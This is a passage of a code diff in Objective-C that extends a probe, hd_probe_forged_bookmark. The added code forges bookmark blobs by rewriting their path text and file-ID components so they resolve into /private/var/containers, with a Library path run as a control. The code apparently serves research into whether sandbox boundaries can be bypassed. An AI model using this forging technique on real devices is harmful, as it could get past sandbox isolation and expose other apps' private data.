@@ -2489,6 +2489,59 @@ NSDictionary *hd_probe_forged_bookmark(NSString *target) {
         [attempts addObject:a];
     }
 
+    // Coherent pass: every copy of the path text and every 0x1004 component rewritten
+    // together, so nothing in the blob still says Media. Alone this cannot be told
+    // apart from "the resolver ignores the blob", so the same pass runs for a path the
+    // provider can already reach (Library, same four components) as a control. If the
+    // control resolves to Library, forging works and a containers EPERM means the
+    // provider's sandbox refuses; if the control still resolves to Media, resolution
+    // never reads what we can edit.
+    NSData *(^coherent)(NSString *, NSDictionary *, NSString **) =
+        ^NSData *(NSString *dest, NSDictionary *compMap, NSString **outErr) {
+        NSMutableDictionary *repl = [NSMutableDictionary dictionary];
+        NSMutableDictionary *tys = [NSMutableDictionary dictionary];
+        NSString *u = [NSString stringWithFormat:@"file://%@/", dest];
+        for (NSDictionary *ent in toc) {
+            uint32_t k = [ent[@"key"] unsignedIntValue];
+            NSData *p = nil;
+            uint32_t t = 0;
+            if (k == 0x2002) { p = [dest dataUsingEncoding:NSUTF8StringEncoding]; t = 0x0101; }
+            else if (k == 0x2005) { p = [u dataUsingEncoding:NSUTF8StringEncoding]; t = 0x0901; }
+            if (!p) continue;
+            repl[ent[@"off"]] = p;
+            tys[ent[@"off"]] = @(t);
+        }
+        for (NSDictionary *leaf in leafCandidates) {
+            NSString *txt = leaf[@"text"] ?: @"";
+            NSString *rep = compMap[txt];
+            if (!rep) continue;
+            repl[leaf[@"off"]] = [rep dataUsingEncoding:NSUTF8StringEncoding];
+            tys[leaf[@"off"]] = leaf[@"type"];
+        }
+        return RebuildLeaves(bm, repl, tys, outErr);
+    };
+    NSArray *coherentRuns = @[
+        @[ @"/private/var/mobile/Library", @{ @"Media": @"Library" },
+           @(-6), @"control: Library" ],
+        @[ canonical, @{ @"mobile": @"containers", @"Media": @"" },
+           @(-7), @"coherent: containers" ],
+        @[ canonical, @{ @"mobile": @"containers", @"Media": @"." },
+           @(-8), @"coherent: containers/." ],
+    ];
+    for (NSArray *run in coherentRuns) {
+        NSString *err = nil;
+        NSData *f = coherent(run[0], run[1], &err);
+        if (!f) {
+            [attempts addObject:@{ @"key": run[2], @"candidate": run[3],
+                                   @"state": @"error", @"error": err ?: @"rebuild failed" }];
+            continue;
+        }
+        NSMutableDictionary *a = [AttemptBookmark(f, canonical) mutableCopy];
+        a[@"key"] = run[2];
+        a[@"candidate"] = run[3];
+        [attempts addObject:a];
+    }
+
     // Last resort: drop the file-ID arrays so resolution has to fall back to the path
     // text records, which this time are rewritten to the target.
     NSData *dropped = RebuildWithKey(bm, 0x1004, nil, 0, YES, nil);
